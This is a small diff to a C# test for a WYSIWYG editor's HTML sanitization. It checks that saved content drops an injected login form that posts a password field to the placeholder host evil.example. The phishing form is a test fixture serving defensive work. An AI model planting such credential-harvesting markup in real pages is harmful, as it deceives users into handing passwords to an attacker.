@@ -73,8 +73,7 @@ public class WysiwygSanitizationTests : ComponentTestBase
     public async Task SavedContent_DropsFormControls()
     {
         // A pasted or stored form could pose as a login prompt inside the content.
-        JSInterop.Setup<string>("getHtml", _ => true)
-            .SetResult("<p>ok</p><form action=\"https://evil.example\"><input name=\"password\"><button>Sign in</button></form>");
+        JSInterop.SetupText("getHtml", "<p>ok</p><form action=\"https://evil.example\"><input name=\"password\"><button>Sign in</button></form>").SetVoidResult();
         string? saved = null;
 
         var cut = Render<WysiwygEditor>(p => p
